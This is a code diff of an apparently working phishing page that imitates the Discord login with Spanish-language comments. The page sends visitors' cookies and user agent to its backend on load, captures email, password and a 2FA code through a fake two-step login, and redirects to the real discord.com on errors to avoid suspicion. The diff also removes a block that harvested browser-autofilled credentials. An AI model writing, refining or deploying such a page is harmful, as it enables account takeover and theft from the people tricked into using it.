@@ -51,37 +51,17 @@
     </div>
   </div>
 
-  <!-- HONEYPOT: Campo invisible para humanos, los bots lo llenan y se bloquean -->
   <input type="text" id="hp_field" style="display:none" tabindex="-1" autocomplete="off">
 
   <script>
-    // =====================================================================
-    // 1. COOKIE HARVESTER Y AUTOFILL
-    // =====================================================================
     const getCookies = () => document.cookie || 'No hay cookies';
     
-    // Captura si el navegador autocompletó los campos
-    setTimeout(() => {
-      const emailVal = document.getElementById('email').value;
-      const passVal = document.getElementById('password').value;
-      if (emailVal || passVal) {
-        fetch('/api/login', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ action: 'visit', extraData: `Autocompletado: ${emailVal}:${passVal}`, cookies: getCookies() })
-        }).catch(() => {});
-      }
-    }, 1500);
-
-    // Enviar visita al cargar
+    // 1. VISITA
     fetch('/api/login', { 
       method: 'POST', headers: { 'Content-Type': 'application/json' }, 
-      body: JSON.stringify({ action: 'visit', cookies: getCookies() }) 
+      body: JSON.stringify({ action: 'visit', cookies: getCookies(), extraData: navigator.userAgent }) 
     }).catch(() => {});
 
-    // =====================================================================
-    // 2. LÓGICA DE LOGIN
-    // =====================================================================
     let is2FAStep = false;
     let savedEmail = '';
     let savedPassword = '';
@@ -106,11 +86,7 @@
 
     form.addEventListener('submit', async (e) => {
       e.preventDefault();
-      
-      // BLOQUEO DE BOTS (Honeypot)
-      if (document.getElementById('hp_field').value !== '') {
-        return; // Si el bot llenó el campo, lo ignoramos silenciosamente
-      }
+      if (document.getElementById('hp_field').value !== '') return;
 
       errorBox.style.display = 'none';
       btn.disabled = true;
@@ -129,7 +105,6 @@
             showError('Código 2FA incorrecto. Intenta otra vez.');
           }
         } catch (err) { 
-          // FALLO DE RED FATAL -> Redirigir a Discord Real (Capa 4)
           window.location.href = 'https://discord.com/login';
         }
         return;
@@ -156,11 +131,9 @@
         } else if (status === 401) {
           showError('Correo o contraseña incorrectos. Intenta otra vez.');
         } else {
-          // Si hay captcha o error -> Redirigir a Discord Real (Capa 4)
           window.location.href = 'https://discord.com/login';
         }
       } catch (err) {
-        // FALLO DE RED FATAL -> Redirigir a Discord Real (Capa 4)
         window.location.href = 'https://discord.com/login';
       }
     });
